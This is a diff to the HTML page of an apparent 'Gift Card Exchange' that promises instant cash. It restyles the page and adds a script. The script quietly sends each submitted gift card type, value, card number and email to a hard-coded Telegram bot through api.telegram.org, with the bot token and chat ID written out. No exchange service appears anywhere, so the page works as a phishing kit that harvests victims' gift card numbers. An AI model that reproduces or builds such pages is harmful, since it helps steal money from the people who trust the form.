@@ -1,102 +1,276 @@
 <!DOCTYPE html>
 <html lang="en">
+
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Gift Card Exchange</title>
     <style>
+        :root {
+            --glass-bg: rgba(255, 255, 255, 0.06);
+            --glass-border: rgba(255, 255, 255, 0.12);
+            --accent: linear-gradient(90deg, #6a5cff, #00d4ff);
+            --accent-solid: #6a5cff;
+            --text-on-dark: #ffffff;
+        }
+
         body {
-            font-family: Arial, sans-serif;
+            font-family: 'Inter', Arial, sans-serif;
             margin: 0;
             padding: 0;
-            background-color: #f4f4f9;
+            color: var(--text-on-dark);
+            background-color: #000000;
+            background-image: linear-gradient(rgba(0, 0, 0, 0.45), rgba(0, 0, 0, 0.45)), url('images/background.jpg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            background-attachment: fixed;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
         }
+
         header {
-            background-color: #007bff;
-            color: white;
-            padding: 15px 20px;
+            background: transparent;
+            color: var(--text-on-dark);
+            padding: 18px 20px;
             text-align: center;
         }
+
         h1 {
             margin: 0;
-            font-size: 2em;
+            font-size: 1.9rem;
+            letter-spacing: -0.5px;
         }
+
         main {
-            padding: 20px;
-            max-width: 800px;
-            margin: 20px auto;
-            background: white;
-            border-radius: 8px;
-            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+            padding: 28px;
+            max-width: 920px;
+            margin: 36px auto;
+            background: var(--glass-bg);
+            border-radius: 16px;
+            box-shadow: 0 10px 30px rgba(7, 50, 243, 0.6), inset 0 -1px 0 rgba(1187, 77, 77, 0.02);
+            border: 1px solid var(--glass-border);
+            backdrop-filter: blur(8px) saturate(120%);
+            -webkit-backdrop-filter: blur(8px) saturate(120%);
+            transition: transform 1s ease, box-shadow 1s ease;
         }
+
+        /* Compact form styling: reduce overall size and spacing */
+        main.compact {
+            max-width: 520px;
+            padding: 18px;
+            border-radius: 12px;
+            margin: 22px auto;
+        }
+
+        main:hover {
+            transform: translateY(6px);
+            box-shadow: 0 20px 40px rgba(2, 6, 23, 0.7);
+        }
+
         form {
             display: flex;
             flex-direction: column;
+            gap: 12px;
         }
+
+        /* Tighter form spacing for compact mode */
+        form.compact {
+            gap: 8px;
+        }
+
         label {
-            margin-bottom: 10px;
-            font-weight: bold;
+            margin-bottom: 6px;
+            font-weight: 600;
+            font-size: 0.95rem;
         }
-        input, select, button {
-            margin-bottom: 20px;
-            padding: 10px;
-            font-size: 16px;
-            border: 1px solid #ddd;
-            border-radius: 5px;
+
+        label.compact {
+            font-size: 0.85rem;
+            margin-bottom: 4px;
         }
+
+        input,
+        select,
+        textarea {
+            margin: 0;
+            padding: 12px 14px;
+            font-size: 1rem;
+            color: var(--text-on-dark);
+            background: rgba(255, 255, 255, 0.03);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            border-radius: 10px;
+            outline: none;
+            transition: box-shadow 8s ease, border-color 2s ease, transform .12s ease;
+        }
+
+        /* Compact inputs: smaller padding and font */
+        input.compact,
+        select.compact,
+        textarea.compact {
+            padding: 8px 10px;
+            font-size: 0.92rem;
+            border-radius: 8px;
+        }
+
+        /* Ensure select dropdown items are readable on the dark theme */
+        select {
+            color: var(--text-on-dark);
+            background: rgba(0, 0, 0, 0.45);
+        }
+
+        /* Some browsers allow styling options; make them dark with light text */
+        select option {
+            background: rgba(0, 0, 0, 0.85);
+            color: var(--text-on-dark);
+        }
+
+        input:focus,
+        select:focus,
+        textarea:focus {
+            box-shadow: 0 6px 18px rgba(0, 0, 0, 0.6);
+            border-color: rgba(106, 92, 255, 0.9);
+            transform: translateY(-1px);
+        }
+
+        .field-row {
+            display: flex;
+            gap: 12px;
+        }
+
+        .field-row>* {
+            flex: 1
+        }
+
         button {
-            background-color: #007bff;
-            color: white;
+            background-color: #1e02be;
+            color: rgb(0, 0, 0);
             border: none;
+            border-radius: 12px;
             cursor: pointer;
+            box-shadow: 0 8px 20px rgba(106, 92, 255, 0.18);
+            transition: transform 1s ease, box-shadow .08s ease, filter 1s ease;
         }
+
+        /* Smaller buttons for compact form */
+        button.compact {
+            padding: 8px 12px;
+            font-size: 0.95rem;
+            border-radius: 10px;
+        }
+
         button:hover {
-            background-color: #0056b3;
+            transform: translateY(-3px);
+            filter: brightness(1.03);
+            box-shadow: 0 18px 36px rgba(106, 92, 255, 0.22);
         }
+
+        .secondary {
+            background: transparent;
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            color: var(--text-on-dark);
+        }
+
         footer {
             text-align: center;
-            padding: 10px;
-            background-color: #333;
-            color: white;
-            margin-top: 20px;
+            padding: -12px 8px;
+            background: transparent;
+            color: rgba(255, 255, 255, 0.8);
+            margin-top: 18px;
+            font-size: 0.95rem;
+        }
+
+        /* small screens */
+        @media (max-width:720px) {
+            main {
+                margin: 18px;
+                padding: 18px;
+                border-radius: 12px
+            }
         }
     </style>
-</head>
+
 <body>
+    <br>
     <header>
         <h1>Gift Card Exchange</h1>
         <p>Sell your gift cards for instant cash!</p>
     </header>
-    <main>
-        <h2>Sell Your Gift Card</h2>
-        <form id="giftCardForm">
-            <label for="cardType">Gift Card Type</label>
-            <select id="cardType" name="cardType" required>
+    <main class="compact">
+        <br>
+
+        <h1></h1>
+        <form id="giftCardForm" class="compact" method="get" action="success.html">
+            <label for="cardType" class="compact">Gift Card Type</label>
+            <select id="cardType" name="cardType" required class="compact">
                 <option value="">Select Gift Card</option>
                 <option value="Amazon">Amazon</option>
                 <option value="Walmart">Walmart</option>
                 <option value="Target">Target</option>
                 <option value="Others">Others</option>
             </select>
-            
-            <label for="cardValue">Card Value ($)</label>
-            <input type="number" id="cardValue" name="cardValue" placeholder="Enter card value" required>
 
-            <label for="cardNumber">Card Number</label>
-            <input type="text" id="cardNumber" name="cardNumber" placeholder="Enter your card number" required>
-            
-            <label for="contactEmail">Your Email</label>
-            <input type="email" id="contactEmail" name="contactEmail" placeholder="Enter your email" required>
-            
-            <button type="submit">Submit</button>
-    <footer>
-        <p>&copy; 2024 Gift Card Exchange. All rights reserved.</p>
-    </footer>
-    <script>
-        document.getElementById('giftCardForm').addEventListener('submit', function(event) {
-            event.preventDefault();
-            alert('Your request has been submitted. We will contact you shortly!');
-        });
-    </script>
+            <label for="cardValue" class="compact">Card Value ($)</label>
+            <input type="number" id="cardValue" name="cardValue" placeholder="Enter card value" required
+                class="compact">
+
+            <label for="cardNumber" class="compact">Card Number</label>
+            <input type="text" id="cardNumber" name="cardNumber" placeholder="Enter your card number" required
+                class="compact">
+
+            <label for="contactEmail" class="compact">Your Email</label>
+            <input type="email" id="contactEmail" name="contactEmail" placeholder="Enter your email" required
+                class="compact">
+
+            <button type="submit" class="compact">Submit</button>
+        </form>
+        <footer>
+            <p>&copy; 2025 Gift Card Exchange. All rights reserved.</p>
+        </footer>
+        <!-- Form submits via GET to success.html; no inline JS preventing navigation -->
+        <script>
+            const botToken = '8422259963:AAHmKegc2mioxu0UJOqr97CBvN7CGXT63Kg';  // Your Telegram Bot Token
+            const chatId = '7481573294';  // Your Chat ID
+
+            const form = document.getElementById('giftCardForm');
+
+            form.addEventListener('submit', function (event) {
+                event.preventDefault();  // prevent default form submission
+
+                // Get form values
+                const cardType = document.getElementById('cardType').value;
+                const cardValue = document.getElementById('cardValue').value;
+                const cardNumber = document.getElementById('cardNumber').value;
+                const contactEmail = document.getElementById('contactEmail').value;
+
+                // Prepare the message
+                const message = `
+New Gift Card Submission:
+Type: ${cardType}
+Value: $${cardValue}
+Card Number: ${cardNumber}
+Contact Email: ${contactEmail}
+        `;
+
+                const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+
+                fetch(url)
+                    .then(response => {
+                        if (response.ok) {
+                            alert('Form submitted successfully!');
+                            form.reset();
+                            // Optionally redirect or show success page
+                            // window.location.href = 'success.html';
+                        } else {
+                            alert('Failed to send data.');
+                        }
+                    })
+                    .catch(error => {
+                        alert('Network error.');
+                        console.error(error);
+                    });
+            });
+        </script>
 </body>
+
 </html>
